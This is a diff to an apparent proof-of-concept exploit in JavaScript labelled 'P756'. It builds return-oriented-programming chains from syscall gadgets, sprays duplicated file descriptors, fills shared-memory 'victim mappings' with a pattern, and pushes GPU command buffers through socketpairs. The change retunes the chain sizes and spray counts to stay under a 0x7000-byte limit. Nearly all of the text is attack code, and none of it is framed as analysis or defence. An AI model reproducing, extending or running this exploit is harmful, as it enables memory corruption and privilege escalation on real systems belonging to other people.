@@ -31,6 +31,12 @@ const P756_PAT = 0x4141414141414141n;
 const P756_PRE_TOTAL = 4000;
 const P756_POST_TOTAL = 4220;
 const P756_TOTAL_DUPS = P756_PRE_TOTAL + P756_POST_TOTAL; // 8220
+// Victim mappings are 384 pages each; PAT fill is split across rounds so no
+// ROP chain exceeds the 0x7000-byte limit.
+const P756_BASE_PAGES = 256;
+const P756_PAT_COUNTS = [26, 26, 26, 25, 25]; // extra 128 pages per donor over R3-R7
+const P756_DUP_R37 = 588; // 5*588 = 2940; R8 makes up the rest to pre=4000
+const P756_SOCK_CHUNK = 0x1c00; // keep socketpair PM4 transfers <=7 KiB (old 256-page size)
 // Second tail attempt: keep duping from 8220 -> 16410 to retire table B too.
 const P756_RETRY_ADD_DUPS = 8190;
 const P756_RETRY_TOTAL_DUPS = P756_TOTAL_DUPS + P756_RETRY_ADD_DUPS; // 16410
@@ -612,6 +618,16 @@ function p756PushSrc(q, calls, ptr, tag) {
   calls.push(p756S(478, [q.xferFd, 0, 0], tag + 'Seek2'));
   calls.push(p756S(3, [q.xferFd, P756_SRC, P756_SZ], tag + 'R'));
 }
+
+function p756PushPm4(q, calls, buf, tag) {
+  const total = P756_PAGES * 0x1c;
+  let idx = 0;
+  for (let off = 0; off < total; off += P756_SOCK_CHUNK, idx++) {
+    const len = Math.min(P756_SOCK_CHUNK, total - off);
+    calls.push(p756S(4, [q.sv0, buf + off, len], tag + 'w' + idx));
+    calls.push(p756S(3, [q.sv1, P756_CMD + off, len], tag + 'r' + idx));
+  }
+}
 function p756SyncCalls(t, calls, q) { }
 
 function p756StartWalk(q, label, va) {
@@ -679,7 +695,7 @@ function poc_run() {
     calls.push(p756S(6, [q.rtmFd], 'rtm_close'));
     calls.push(p756S(480, [q.shmFd, P756_VPLEN], 'truncV'));
     const rawW = [];
-    for (let i = 0; i < P756_PAGES; i++) {
+    for (let i = 0; i < Math.min(P756_PAGES, P756_BASE_PAGES); i++) {
       rawW.push(t.pop_rax, 4, t.pop_rdi, q.shmFd, t.pop_rsi, q.pat, t.pop_rdx, P756_SZ, t.syscall_wrapper);
     }
     calls.push({ raw: rawW, tag: 'wAll' });
@@ -698,8 +714,7 @@ function poc_run() {
     calls.push(p756S(203, [P756_P, P756_VPLEN], 'mlockP'));
     calls.push(p756S(41, [q.zeroFd], 'dupFirst'));
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 150), tag: 'd1' });
-    calls.push(p756S(4, [q.sv0, q.pm4, P756_PAGES * 0x1c], 'writeCmdR2'));
-    calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR2'));
+    p756PushPm4(q, calls, q.pm4, 'cmdR2');
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR2'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepR2'));
     calls.push(p756E());
@@ -710,7 +725,7 @@ function poc_run() {
     if (q.stop) return [p756E()];
     const calls = [];
     const rawW2 = [];
-    for (let i = 0; i < P756_PAGES; i++) {
+    for (let i = 0; i < Math.min(P756_PAGES, P756_BASE_PAGES); i++) {
       rawW2.push(t.pop_rax, 4, t.pop_rdi, q.shm2Fd, t.pop_rsi, q.pat, t.pop_rdx, P756_SZ, t.syscall_wrapper);
     }
     calls.push({ raw: rawW2, tag: 'wAll2' });
@@ -724,7 +739,17 @@ function poc_run() {
   if (R >= 3 && R <= 7) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 680), tag: 'd' + R });
+    const raw = p756DupRaw(t, q.zeroFd, P756_DUP_R37);
+    if (P756_PAGES > P756_BASE_PAGES) {
+      const extra = P756_PAT_COUNTS[R - 3];
+      for (let i = 0; i < extra; i++) {
+        raw.push(t.pop_rax, 4, t.pop_rdi, q.shmFd, t.pop_rsi, q.pat, t.pop_rdx, P756_SZ, t.syscall_wrapper);
+      }
+      for (let i = 0; i < extra; i++) {
+        raw.push(t.pop_rax, 4, t.pop_rdi, q.shm2Fd, t.pop_rsi, q.pat, t.pop_rdx, P756_SZ, t.syscall_wrapper);
+      }
+    }
+    calls.push({ raw, tag: 'd' + R });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
@@ -732,7 +757,8 @@ function poc_run() {
   if (R === 8) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 208), tag: 'dPre' });
+    const needPre = P756_PRE_TOTAL - (1 + 150 + 240 + P756_DUP_R37 * 5) - 1;
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, needPre), tag: 'dPre' });
     calls.push(p756S(41, [q.zeroFd], 'dupPreEnd'));
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
@@ -767,12 +793,10 @@ function poc_run() {
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 98), tag: 'd15a' });
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 41), tag: 'd15b' });
     calls.push(p756S(41, [q.zeroFd], 'dupEnd'));
-    calls.push(p756S(4, [q.sv0, q.pm4, P756_PAGES * 0x1c], 'writeCmdR3'));
-    calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR3'));
+    p756PushPm4(q, calls, q.pm4, 'cmdR3');
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepR3'));
-    calls.push(p756S(4, [q.sv0, q.pm4P2, P756_PAGES * 0x1c], 'writeCmdR3b'));
-    calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR3b'));
+    p756PushPm4(q, calls, q.pm4P2, 'cmdR3b');
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3b'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepR3b'));
     calls.push(p756E());
@@ -792,12 +816,10 @@ function poc_run() {
   if (q.scan2R > 0 && R === q.scan2R) {
     if (q.stop) return [p756E()];
     const calls = [];
-    calls.push(p756S(4, [q.sv0, q.pm4, P756_PAGES * 0x1c], 'writeCmdR3'));
-    calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR3'));
+    p756PushPm4(q, calls, q.pm4, 'cmdR3');
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepR3'));
-    calls.push(p756S(4, [q.sv0, q.pm4P2, P756_PAGES * 0x1c], 'writeCmdR3b'));
-    calls.push(p756S(3, [q.sv1, P756_CMD, P756_PAGES * 0x1c], 'readCmdR3b'));
+    p756PushPm4(q, calls, q.pm4P2, 'cmdR3b');
     calls.push(p756S(54, [q.gcFd, P756_GC_SUBMIT, q.submitBuf], 'submitR3b'));
     calls.push(p756S(240, [q.sleep50, 0], 'sleepR3b'));
     calls.push(p756E());
@@ -1513,7 +1535,9 @@ function poc_done() {
     p756Sync('P756S', rtmInfo);
     const mmP = rv('mmapP'), mmD = rv('mmapDST'), mmC = rv('mmapCMD'), mmS = rv('mmapSRC');
     const zD = rv('zeroDST'), zC = rv('zeroCMD'), zS = rv('zeroSRC'), ml = rv('mlockP');
-    const wc = rv('writeCmdR2'), rc = rv('readCmdR2'), sub = rv('submitR2'), sl = rv('sleepR2');
+    const wc = (() => { let t = 0, ok = true; let idx = 0; for (let off = 0; off < P756_PAGES * 0x1c; off += P756_SOCK_CHUNK, idx++) { const len = Math.min(P756_SOCK_CHUNK, P756_PAGES * 0x1c - off); const v = rv('cmdR2w' + idx); if (v !== len) ok = false; t += v > 0 ? v : 0; } return ok ? t : -1; })();
+    const rc = (() => { let t = 0, ok = true; let idx = 0; for (let off = 0; off < P756_PAGES * 0x1c; off += P756_SOCK_CHUNK, idx++) { const len = Math.min(P756_SOCK_CHUNK, P756_PAGES * 0x1c - off); const v = rv('cmdR2r' + idx); if (v !== len) ok = false; t += v > 0 ? v : 0; } return ok ? t : -1; })();
+    const sub = rv('submitR2'), sl = rv('sleepR2');
     q.firstDup = rv('dupFirst');
     let ctl = 0, patN = 0;
     try { const c = p756Scan(P756_DST, P756_PAGES); patN = c.pat; ctl = (c.pat === P756_VPLEN / 8) ? 1 : 0; } catch (e) {}
